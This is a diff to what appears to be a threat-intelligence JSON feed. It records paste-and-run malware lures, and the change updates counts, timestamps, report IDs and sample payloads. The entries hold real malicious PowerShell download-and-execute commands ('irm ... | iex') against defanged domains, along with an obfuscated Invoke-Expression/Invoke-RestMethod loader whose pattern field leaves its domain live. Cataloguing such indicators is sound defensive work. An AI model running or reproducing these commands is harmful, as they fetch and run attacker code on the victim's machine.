@@ -266,20 +266,22 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 5,
-    "ReportCount": 5,
+    "DistinctPayloadCount": 6,
+    "ReportCount": 6,
     "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
-    "LastSeen": "2026-12-18T03:36:06.061000+00:00",
+    "LastSeen": "2026-12-18T05:13:23.956000+00:00",
     "ReportIds": [
       "cmxs7211x05lx0omle1hssyjv",
       "cmxs8h1oh05my0omlwqnr0l6f",
       "cmxs8he5x05nt0oml2lhm2bg4",
       "cmxsa9wxt05pw0omlcydqc5mb",
-      "cmxsfrown05tt0oml0xguqyqu"
+      "cmxsfrown05tt0oml0xguqyqu",
+      "cmxsj8tdy079d0oml9uxwrd4v"
     ],
     "PayloadExamples": [
       "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
       "irm 'https://prediyama[.]icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d' | iex;",
+      "irm 'https://prediyama[.]icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2' | iex;",
       "irm 'https://prediyama[.]icu/buEQw25Ig7Blksvw=0e70485b1828d5aa' | iex;",
       "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
       "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
@@ -610,16 +612,17 @@
   {
     "Pattern": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot.com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
+    "ReportCount": 7,
     "FirstSeen": "2026-12-17T09:52:29.386000+00:00",
-    "LastSeen": "2026-12-18T04:29:09.271000+00:00",
+    "LastSeen": "2026-12-18T05:02:14.924000+00:00",
     "ReportIds": [
       "cmxrdrvjf04ni0oml5us1xsf4",
       "cmxrdspq804tj0omlqinyrh8z",
       "cmxs01clt05a40omlzqc1dyhw",
       "cmxs0g9bt05bn0omll82hojcw",
       "cmxshiy3x07010omlbhlfxol0",
-      "cmxshnx1p074u0omlxqrh7hb4"
+      "cmxshnx1p074u0omlxqrh7hb4",
+      "cmxsiuh4u075y0omldnz7awiz"
     ],
     "PayloadExamples": [
       "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\""
